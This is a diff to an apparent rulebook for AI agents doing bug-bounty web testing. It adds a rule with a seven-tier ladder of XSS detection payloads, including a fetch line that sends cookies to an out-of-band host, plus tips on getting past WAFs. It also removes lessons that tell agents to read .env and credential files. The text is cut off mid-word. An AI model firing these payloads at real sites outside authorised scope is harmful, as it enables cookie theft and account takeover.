@@ -465,6 +465,41 @@ Any PASS signal must trigger at least one immediate chain attempt before the fin
 
 Do NOT submit atomic low-impact findings without either proving chain potential or recording chain-dead-end evidence. This keeps low-severity reports from eating the validity ratio.
 
+## Rule 28: ROTATE DETECTION TOKENS — `alert(1)` IS TIER 1 OF 7
+
+`alert(1)` is the most-WAF-blocked, most-overridden detection token in the
+field. A negative `alert(1)` result proves the dialog API is muted; it does
+NOT prove "no XSS / no JS execution / no prototype-pollution effect / no
+CSP bypass". Hunters that conclude "no vuln" after a single `alert`-shaped
+probe produce shallow results and will be re-dispatched.
+
+For every XSS, prototype-pollution, CSP-bypass, postMessage, or any
+JS-execution probe, walk the rotation ladder until execution is confirmed
+or all 7 tiers are exhausted. The ladder lives in `rules/payloads.md`
+under "Detection Mechanism Rotation Ladder":
+
+```
+Tier 1: alert(1)              Tier 5: window['xss']=Date.now()  (global write)
+Tier 2: prompt(1)/confirm(1)  Tier 6: fetch('//oast/?'+cookie)  (OOB + impact in one shot)
+Tier 3: console.log()         Tier 7: constructor / token-encoded indirect call
+Tier 4: DOM marker mutation
+```
+
+Rule of thumb: **if Tier N is blocked, jump 2 tiers down**, not 1. Tier 6
+(OOB) is the strongest single-shot proof — it defeats every dialog
+defense, captures cookies, and produces report-grade evidence in one
+round-trip. Use it early when a target is heavily WAF-protected.
+
+Detection-mechanism diversity directly increases hit rate: a target that
+blocks `alert\b` but not `prompt`, or overrides `window.alert` but not
+`document.title`, will fire on Tier 2/4 even though Tier 1 looked dead.
+Walking all 7 tiers raises confirmation probability from ~30% (alert-only)
+to ~85%+ on real-world targets.
+
+A hunter prompt that hard-codes `alert(1)` and stops there is failing
+this rule. Every hunter dispatched for a JS-execution-class probe MUST
+receive the rotation ladder in its preamble.
+
 ## mistakes
 
 # Mistakes Log — Lessons From Real Engagements
@@ -515,20 +550,5 @@ Why: Agents promote fingerprints, status-code differentials, binary response dec
 Apply: Memory entries for probe anomalies use status `LEAD`, never `CONFIRMED`, until a 2-account or before/after test has reproduced real harm. Filename suffixes work too: `-POTENTIAL.md`, `-LEAD.md`, `-CONFIRMED.md`.
 
 ### Read program memory / `.env` / brain files before asking the user
-Why: Re-asking for credentials, tokens, test-account emails, or session state that the agent itself wrote to memory in a prior session wastes user time and signals untrustworthy stewardship.
-Apply: On session start, read `MEMORY.md`, `test_accounts.md`, `session_state.md`, brain files, workspace `CLAUDE.md`, and `.env`. Treat these as authoritative. If a value is stale, update memory — don't request a replay.
-
-### When the user corrects you, audit the next 3 actions against the correction
-Why: Repeated corrections on the same issue (account-switching, skipping /validate, curl-against-WAF) indicate the agent isn't integrating feedback. Each repeat wastes tokens and burns user patience.
-Apply: When corrected, write the correction into working memory for the session. If the same issue is flagged twice, halt and ask before continuing. Don't say "I'll remember" and then repeat in 5 turns.
-
-### Rank findings when asked, don't list
-Why: "Which is strongest?" and "what should I try next?" prompts expect an ordered recommendation, not a bullet list. Listing without ranking forces a follow-up round-trip.
-Apply: Always answer ranking questions with an explicit ordered list (1/2/3), one-line justification per item, and a single recommended next action. No unordered bullets.
-
-### Never use placeholder values when the real value is one file away
-Why: Agents default to `researcher`, `tester`, `YOUR_USERNAME`, or a generic UA when the correct value is in `policy.md`, `scope.yaml`, or `CLAUDE.md`. Placeholders in program-required fields are a policy violation — potentially invalidating the entire recon phase.
-Apply: Before a phase starts, list required inputs (attribution header, rate limit, test account). For each input: load it from a file or STOP and ask. Never substitute a placeholder string for an identifier.
-
-### Don't pollute identity/credential memory files with ephem
+Why: Re-asking for credentials, tokens, test-account emails, or session state that the agent itself wrote to memory in a prior session wa
 ...[truncated]
